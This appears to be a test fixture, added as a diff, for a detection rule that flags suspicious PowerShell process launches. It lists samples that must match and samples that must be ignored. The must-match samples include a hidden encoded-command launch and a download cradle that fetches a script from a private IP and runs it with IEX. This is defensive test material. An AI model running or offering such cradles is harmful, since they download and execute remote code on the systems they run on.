@@ -1,0 +1,23 @@
+{
+  "rule_id": "9b2f4c10-4111-4a22-9c33-000000000111",
+  "must_match": [
+    {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -NoP -W Hidden -enc SQBFAFgA"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -c IEX(New-Object Net.WebClient).DownloadString('http://10.66.66.50/a.ps1')"
+    }
+  ],
+  "must_ignore": [
+    {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -Command Get-Date"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -enc AAA -Path C:\\Program Files\\Elastic\\Agent\\check.ps1"
+    }
+  ]
+}
